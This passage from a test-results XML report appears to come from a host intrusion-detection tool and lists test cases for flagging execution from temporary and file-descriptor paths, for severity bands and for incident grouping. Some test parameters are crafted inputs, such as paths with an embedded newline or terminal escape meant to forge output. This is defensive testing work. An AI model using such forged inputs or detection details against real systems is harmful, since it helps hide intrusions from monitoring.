name="test_malformed_or_nonregular_metadata_cannot_match[link_count-None]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[file_type-16384]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[file_type-True]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[inode-True]" time="0.003" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[identity_scope-userspace_stat]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[version-True]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[version-2]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[filesystem_magic-None]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[scope-original_script]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[capture_method-stat_after_exec]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_malformed_or_nonregular_metadata_cannot_match[reason-read_failure]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_absent_or_invalid_container_does_not_match[None]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_absent_or_invalid_container_does_not_match[value1]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_absent_or_invalid_container_does_not_match[metadata]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_absent_or_invalid_container_does_not_match[value3]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_absent_or_invalid_container_does_not_match[0]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_historical_v1_metadata_is_not_rescored" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[pid-True]" time="0.003" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[pid-2147483648]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[uid-1000]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[boot_id-None]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[kernel_event_time_ns-999]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[process_start_time_ns-False]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[name-]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_incomplete_or_malformed_exec_evidence_cannot_match[executed_at-not-a-time]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_only_successful_exec_observations_are_eligible[process.started]" time="0.001" /><testcase classname="tests.detection.test_exec_file" name="test_only_successful_exec_observations_are_eligible[process.exited]" time="0.001" /><testcase classname="tests.detection.test_exec_file" name="test_only_successful_exec_observations_are_eligible[system.status]" time="0.002" /><testcase classname="tests.detection.test_exec_file" name="test_polling_cannot_claim_kernel_file_evidence" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/tmp/demo-1000-EXEC_TEMP_PATH-low-10]" time="0.003" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/var/tmp/build/program-1000-EXEC_TEMP_PATH-low-10]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/dev/shm/program-1000-EXEC_TEMP_PATH-low-10]" time="0.003" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/tmp/installer-0-EXEC_TEMP_PATH_UID0-low-20]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/dev/fd/3-1000-EXEC_FD_PATH-low-10]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/proc/self/fd/0-1000-EXEC_FD_PATH-low-10]" time="0.003" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/proc/42/fd/8-0-EXEC_FD_PATH-low-10]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/proc/thread-self/fd/9-1000-EXEC_FD_PATH-low-10]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_default_execution_pack_returns_one_explainable_evidence_linked_match[/dev/fd/3/bin/true-1000-EXEC_FD_PATH-low-10]" time="0.003" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/usr/bin/python3]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/usr/bin/bash]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/home/student/build/demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmpx/demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/var/tmpx/demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/dev/shmx/demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[./demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[tmp/demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/../usr/bin/true]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/./demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[//tmp/demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp//demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/proc/42/fd/not-a-number]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/proc/0/fd/3]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/dev/fd/-1]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/dev/fd/3/../demo]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/proc/self/fdx/3]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/demo\nforged]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/demo\x1b[31m]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[pid-True]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[pid-0]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[pid-42]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[uid-None]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[uid-True]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[uid--1]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[uid-4294967296]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[uid-0]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[executable-None]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[boot_id-invalid]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[boot_id-None]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[process_start_time_ns-None]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[process_start_time_ns-True]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_execution_pack_fails_closed_for_malformed_used_evidence[kernel_event_time_ns-999]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_snapshot_and_other_events_cannot_match_execution_rules[process.started]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_snapshot_and_other_events_cannot_match_execution_rules[process.exited]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_snapshot_and_other_events_cannot_match_execution_rules[system.status]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_compiled_development_program_is_context_only_not_high_risk_malware" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_unknown_source_cannot_claim_enhanced_exec_evidence" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_long_reported_path_keeps_full_evidence_but_bounds_persisted_reason" time="0.012" /><testcase classname="tests.detection.test_execution" name="test_non_kernel_pid_cannot_overflow_the_detection_reason[out-of-range]" time="0.002" /><testcase classname="tests.detection.test_execution" name="test_non_kernel_pid_cannot_overflow_the_detection_reason[huge]" time="0.002" /><testcase classname="tests.detection.test_rules" name="test_process_started_rule_matches_verified_transition" time="0.001" /><testcase classname="tests.detection.test_rules" name="test_process_started_rule_ignores_irrelevant_or_malformed_event" time="0.001" /><testcase classname="tests.detection.test_rules" name="test_listener_opened_rule_matches_proved_transition" time="0.001" /><testcase classname="tests.detection.test_rules" name="test_listener_opened_rule_ignores_irrelevant_or_malformed_event" time="0.001" /><testcase classname="tests.detection.test_rules" name="test_default_engine_does_not_detect_listener_snapshot" time="0.001" /><testcase classname="tests.detection.test_rules" name="test_python_development_listener_open_is_only_a_low_risk_transition" time="0.001" /><testcase classname="tests.detection.test_scoring" name="test_risk_score_sums_contributions_and_clamps_at_100" time="0.002" /><testcase classname="tests.detection.test_scoring" name="test_risk_score_rejects_negative_contribution" time="0.004" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[0-informational]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[5-informational]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[9-informational]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[10-low]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[20-low]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[29-low]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[30-medium]" time="0.002" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[35-medium]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[59-medium]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[60-high]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[75-high]" time="0.002" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[79-high]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[80-critical]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[95-critical]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_bands[100-critical]" time="0.002" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_out_of_range[-1]" time="0.002" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_out_of_range[101]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_out_of_range[1000]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_non_int[True]" time="0.002" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_non_int[False]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_non_int[10.0]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_severity_for_score_rejects_non_int[10]" time="0.001" /><testcase classname="tests.detection.test_severity" name="test_bands_are_strictly_increasing_and_distinct" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_every_default_rule_severity_matches_its_score_band" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_default_spectrum_is_exactly_the_product_contract" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_weak_context_rules_stay_below_promotion_floor" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_command_behavior_rules_declare_their_behavior_score" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_dangerous_behaviors_outrank_context_signals" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[0]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[1]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[2]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[3]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[4]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[5]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[6]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[7]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[8]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[9]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[10]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[11]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[12]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[13]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[14]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[15]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[16]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[17]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[18]" time="0.003" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[19]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[20]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[21]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[22]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[23]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[24]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[25]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[26]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[27]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[28]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[29]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[30]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[31]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[32]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[33]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[34]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[35]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[36]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[37]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[38]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[39]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[40]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[41]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[42]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[43]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[44]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[45]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[46]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[47]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[48]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[49]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[50]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[51]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[52]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[53]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[54]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[55]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[56]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[57]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[58]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[59]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[60]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[61]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[62]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[63]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[64]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[65]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[66]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[67]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[68]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[69]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[70]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[71]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[72]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[73]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[74]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[75]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[76]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[77]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[78]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[79]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[80]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[81]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[82]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[83]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[84]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[85]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[86]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[87]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[88]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[89]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[90]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[91]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[92]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[93]" time="0.002" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[94]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[95]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[96]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[97]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[98]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[99]" time="0.001" /><testcase classname="tests.detection.test_severity_policy" name="test_incident_aggregate_uses_the_same_bands[100]" time="0.001" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_groups_same_process_incarnation_without_claiming_attack_certainty" time="0.004" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[strategy]" time="0.002" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[confidence]" time="0.002" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[score]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[device]" time="0.002" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[source]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[incomplete]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[argv]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[pid]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[started_at]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[future_start]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[event_time]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[detection_device]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[detection_source]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[evidence]" time="0.004" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[unknown_rule]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[forged_score]" time="0.002" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[extra_event]" time="0.003" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[numeric_started_at]" time="0.002" /><testcase classname="tests.incident.test_behavior_policy" name="test_policy_rejects_malformed_or_conflicting_evidence[boolean_indexed_pid]" time="0.002" /><testcase classname="tests.incident.test_behavior_policy" name="test_pid_reuse_has_different_group_and_low_context_creates_no_candidate" time="0.004" /><testcase classname="tests.incident.test_incident_service" name="test_registry_register_and_lookup" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_registry_no_match_returns_empty" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_registry_duplicate_raises" time="0.003" /><testcase classname="tests.incident.test_incident_service" name="test_registry_clear_removes_all" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_registry_multi_strategy" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_hash_to_lock_id_is_deterministic" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_hash_to_lock_id_is_int_in_signed_64_range" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_hash_to_lock_id_different_keys_mostly_different" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[0-informational]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[9-informational]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[10-low]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[29-low]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[30-medium]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[59-medium]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[60-high]" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[79-high]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[80-critical]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_compute_severity[100-critical]" time="0.002" /><testcase classname="tests.incident.test_incident_service" name="test_no_policy_registered_skips_promotion" time="0.004" /><testcase classname="tests.incident.test_incident_service" name="test_low_confidence_skips_promotion" time="0.003" /><testcase classname="tests.incident.test_incident_service" name="test_low_score_skips_promotion" time="0.003" /><testcase classname="tests.incident.test_incident_service" name="test_never_promote_policy_skips" time="0.003" /><testcase classname="tests.incident.test_incident_service" name="test_always_promote_policy_returns_decision" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_never_promote_policy_returns_none" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_independent_registry_instances_are_isolated" time="0.001" /><testcase classname="tests.incident.test_incident_service" name="test_hash_to_lock_id_collision_does_not_affect_grouping_key" time="0.001" /><testcase classname="tests.integration.test_credential_validator" name="test_validator_refuses_daily_host_even_with_matching_machine_flag" time="0.009" /><testcase classname="tests.integration.test_credential_validator" name="test_validator_refuses_missing_feature_consent_before_capture" time="0.006" /><testcase classname="tests.integration.test_credential_validator" name="test_backend_synthetic_or_lifecycle_health_cannot_count_as_native_proof[report0]" time="0.005" /><testcase classname="tests.integration.test_credential_validator" name="test_backend_synthetic_or_lifecycle_health_cannot_count_as_native_proof[report1]" time="0.004" /><testcase classname="tests.integration.test_credential_validator" 